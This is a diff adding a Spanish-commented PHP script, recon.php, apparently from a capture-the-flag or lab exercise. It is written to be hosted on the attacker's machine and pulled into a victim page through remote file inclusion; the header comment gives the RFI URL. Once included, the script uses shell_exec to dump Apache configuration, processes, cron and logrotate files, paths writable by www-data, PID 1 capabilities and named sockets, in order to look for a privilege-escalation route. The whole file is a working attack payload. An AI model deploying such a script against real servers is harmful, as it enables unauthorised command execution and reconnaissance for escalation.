@@ -1,0 +1,64 @@
+<?php
+// recon.php - Alojar en servidor propio e incluir vía RFI:
+// http://victima/contenido.php?page=http://TU-IP:PUERTO/recon.php
+header("Content-Type: text/plain");
+
+function sep($t) { echo "\n===== $t =====\n"; }
+function run($cmd) {
+    $out = shell_exec($cmd . " 2>&1");
+    echo $out === null ? "[sin salida / fallo]\n" : $out . "\n";
+}
+
+sep("1. Configuración Apache completa");
+foreach ([
+    "/etc/apache2/apache2.conf",
+    "/etc/apache2/sites-enabled/000-default.conf",
+    "/etc/apache2/conf-enabled/serve-cgi-bin.conf",
+    "/etc/apache2/ports.conf"
+] as $f) {
+    echo "--- $f ---\n";
+    echo is_readable($f) ? file_get_contents($f) : "No accesible\n";
+}
+
+sep("1b. Módulos y vhosts activos");
+run("apache2ctl -S");
+echo "--- módulos ---\n";
+run("apache2ctl -M");
+echo "--- conf-enabled / mods-enabled ---\n";
+run("ls -la /etc/apache2/conf-enabled/ /etc/apache2/mods-enabled/");
+
+sep("2. Búsqueda de segunda invocación de execme.sh / lalala.sh");
+run("grep -RIn 'execme\\.sh\\|lalala\\.sh' / 2>/dev/null | grep -v '^Binary'");
+echo "--- posibles supervisores de contenedor ---\n";
+run("ls -la /etc/services.d /etc/cont-init.d /etc/cont-finish.d /var/run/s6 /etc/supervisor* /etc/init.d /etc/systemd");
+echo "--- cgroup de PID 1 ---\n";
+run("cat /proc/1/cgroup");
+
+sep("3. Procesos actuales");
+run("ps -eo pid,ppid,uid,euid,stat,args");
+
+sep("4. Logrotate");
+run("cat /etc/logrotate.d/apache2");
+echo "--- versión ---\n";
+run("logrotate --version");
+echo "--- logs apache ---\n";
+run("ls -la /var/log/apache2/");
+echo "--- cron que invoca logrotate ---\n";
+run("grep -RIn logrotate /etc/cron* /etc/crontab");
+
+sep("5. Cron: contenido y permisos");
+run("ls -la /etc/cron.d/ /etc/cron.daily/ /etc/cron.hourly/ /etc/crontab /var/spool/cron/crontabs/");
+run("for f in /etc/cron.d/*; do echo \"-- \$f --\"; cat \"\$f\" 2>/dev/null; done");
+
+sep("6. Rutas escribibles por www-data (puede tardar)");
+run("timeout 20 find / -xdev -writable -not -path '/proc/*' 2>/dev/null | grep -vE '^/(tmp|var/www/html/img|var/lib/php/sessions)(/|\$)'");
+
+sep("7. Capacidades y descriptores de PID 1");
+run("cat /proc/1/status | grep -i cap");
+run("ls -la /proc/1/fd");
+
+sep("8. Sockets y pipes con nombre");
+run("find / -xdev \\( -type s -o -type p \\) -not -path '/proc/*' 2>/dev/null -exec ls -la {} \\;");
+
+sep("FIN");
+?>
